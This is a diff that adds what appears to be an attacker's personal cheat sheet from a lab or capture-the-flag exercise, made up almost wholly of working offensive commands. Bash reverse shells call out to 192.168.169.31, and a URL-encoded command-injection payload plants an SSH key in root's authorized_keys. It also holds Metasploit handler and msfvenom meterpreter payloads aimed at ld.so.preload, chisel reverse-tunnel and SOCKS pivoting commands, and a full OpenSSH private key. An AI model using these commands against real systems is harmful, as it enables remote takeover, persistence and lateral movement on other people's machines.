@@ -1,0 +1,59 @@
+python3 -c "import pty; pty.spawn('/bin/bash')"
+
+
+
+python3 -c "import pty; pty.spawn('/bin/bash')"
+
+
+export TERM=xterm-256color
+
+
+
+bash -c 'exec bash -i &>/dev/tcp/192.168.169.31/4444 <&1'
+
+
+
+nohup bash -c 'exec bash -i %26>/dev/tcp/192.168.169.31/4446 <%261' > /dev/null 2>& &
+
+
+
+ip=127.0.0.1+%0Aecho+"ssh-ed25519+AAAAC3NzaC1lZDI1NTE5AAAAIMzQ0e5rqRTC6tUelSOGIKo0xdxkevp7EbOc6oBEVUa2+eddsa-key-20260731"+>+/root/.ssh/authorized_keys+%0Acat+/root/.ssh/authorized_keys&submit=
+
+
+msfconsole -q -x "use exploit/multi/handler; set PAYLOAD linux/x64/meterpreter/reverse_tcp; set LHOST 192.168.56.100; set LPORT 9999; exploit -j"
+
+
+
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMzQ0e5rqRTC6tUelSOGIKo0xdxkevp7EbOc6oBEVUa2 eddsa-key-20260731
+
+-----BEGIN OPENSSH PRIVATE KEY-----
+b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtz
+c2gtZWQyNTUxOQAAACDM0NHua6kUwurVHpUjhiCqNMXcZHr6exGznOqARFVGtgAA
+AKBStYEmUrWBJgAAAAtzc2gtZWQyNTUxOQAAACDM0NHua6kUwurVHpUjhiCqNMXc
+ZHr6exGznOqARFVGtgAAAEANXqkM5KbWGzHB7M77Zlnz/7hs1w7a6nTZlaI8dwfV
+FczQ0e5rqRTC6tUelSOGIKo0xdxkevp7EbOc6oBEVUa2AAAAEmVkZHNhLWtleS0y
+MDI2MDczMQECAwQFBgcICQoL
+-----END OPENSSH PRIVATE KEY-----
+
+
+
+
+
+msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=192.168.169.31 LPORT=4446 -f elf > ld.so.preload
+
+
+
+# chisle
+
+chisel client 192.168.169.31:8081 R:9229:127.0.0.1:9229 => target
+
+chisel server --port 9229 => on my machine 
+
+# chisle all port
+chisel server --reverse --port 8081 => on mine
+
+chisel client 192.168.169.31:8081 R:socks => on target
+
+then use this : proxychains nmap -sT 127.0.0.1 => not worked.
+
+chisel client 192.168.169.31:8081 R:3000:127.0.0.1:3000 R:9000:127.0.0.1:9000 R:8088:127.0.0.1:8088 R:8089:127.0.0.1:8089 R:3306:127.0.0.1:3306
